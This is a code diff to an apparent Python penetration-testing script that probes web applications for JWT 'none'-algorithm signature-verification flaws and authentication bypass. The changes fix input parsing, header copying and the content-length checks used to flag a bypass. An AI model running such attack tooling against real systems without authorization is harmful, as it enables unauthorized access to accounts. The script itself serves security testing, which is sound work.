@@ -50,17 +50,18 @@ def takeUserInput():
     testWithContentLength = input("Do you want to look for a valid response content length?...enter Y or y:")
 
     if testWithContentLength == 'Y' or testWithContentLength == 'y':
-        rangeDifferenceInContentLength=input("Enter the imbalance in content length acceptable for a valid response:")
+        testWithContentLength = True
+        rangeDifferenceInContentLength=int(input("Enter the imbalance in content length acceptable for a valid response:"))
     else:
         testWithContentLength = False
 
     testAuthBypass = input("Do you want to test for Authentication bypass?... enter Y or y:")
     if testAuthBypass == 'y' or testAuthBypass == 'Y':
-        authBypassResponseStatus = input("Enter successful auth bypass response Status:")
+        authBypassResponseStatus = int(input("Enter successful auth bypass response Status:"))
         validContentLength = input("Do you have a valid response's content length for successful auth bypass?...enter Y, or y:")
         if validContentLength == 'y' or validContentLength =='Y':
-            authBypassContentLength = input("Enter Valid Response Content Length:")
-            authBypassRangeDifferenceInContentLength = input("Enter the imbalance in content length acceptable for an auth bypass response:")
+            authBypassContentLength = int(input("Enter Valid Response Content Length:"))
+            authBypassRangeDifferenceInContentLength = int(input("Enter the imbalance in content length acceptable for an auth bypass response:"))
         else:
             authBypassContentLength=False
             authBypassRangeDifferenceInContentLength = False
@@ -146,7 +147,7 @@ def checkValidStatusAndLenght():
 def testFlawedSignatureVerificationNONEattack(_JWTparameterName=None, _JWT=None):
 
     global JWT, JWTparameterName, validResponseContentLength, validResponseStatus, decodedJWTHeader, testWithContentLength
-    _decodedJWTHeader=decodedJWTHeader
+    _decodedJWTHeader=decodedJWTHeader.copy()
     _encodedJWTHeader=None
 
     if _JWTparameterName is None:
@@ -166,20 +167,23 @@ def testFlawedSignatureVerificationNONEattack(_JWTparameterName=None, _JWT=None)
     response=doHTTP(makeJWTADictionry(_JWTparameterName, cookiesToSend), "testFlawedSignatureVerificationNONEattack")
 
     if response.status_code == validResponseStatus:
-        if testWithContentLength!=False:
-            if abs(len(response.content) - validResponseContentLength):
-                print(f"Potential Bypass Found!")
-                print(response.text)
-        elif testWithContentLength==False: 
-            print(f"Potential Bypass Found!")
-            print(response.text)
+        if testWithContentLength:
+            if abs(len(response.content) - validResponseContentLength) <= rangeDifferenceInContentLength:
+                print(f"Matching Content Length")
+            else:
+                print(f"Matched Status, but content length different, response-content-length:{len(response.content)}, valid response{validResponseContentLength}")
         else:
-            print(f"Alert from testFlawedSignatureVerificationNONEattack, should not reach me")
+            #run when no content length matching [testWithContentLength==false]
+            print("Potential Bypass found!...printing response")
+            print(response.text)
+    else:
+        print(f"Response Status do not match:{response.status_code} != {validResponseStatus}")
+        
 #----------------AUTH BYPASS FUNCTIONS-------------------------------
 
 def authBypassViaFlawedSignatureVerificationNONEattack(_JWTparameterName=None, _JWT=None):
     global JWT, JWTparameterName, decodedJWTHeader, authBypassResponseStatus, authBypassContentLength, authBypassRangeDifferenceInContentLength
-    _decodedJWTHeader=decodedJWTHeader
+    _decodedJWTHeader=decodedJWTHeader.copy()
     _encodedJWTHeader=None
 
     if _JWTparameterName is None:
@@ -200,7 +204,7 @@ def authBypassViaFlawedSignatureVerificationNONEattack(_JWTparameterName=None, _
 
     if response.status_code == authBypassResponseStatus:
         if authBypassContentLength!=False:
-            if abs(len(response.content) - authBypassContentLength):
+            if abs(len(response.content) - authBypassContentLength) <=authBypassRangeDifferenceInContentLength:
                 print(f"Potential Bypass Found...printing response content")
                 print(response.text)
         elif authBypassContentLength==False:
@@ -214,8 +218,7 @@ def startExecution():
     makeHeadersADictionary()
     makeJWTADictionry()
     decodeJWT()
-    if testWithContentLength =='y' or 'Y':
-        checkValidStatusAndLenght()
+    checkValidStatusAndLenght()
     testFlawedSignatureVerificationNONEattack()
     authBypassViaFlawedSignatureVerificationNONEattack()
     
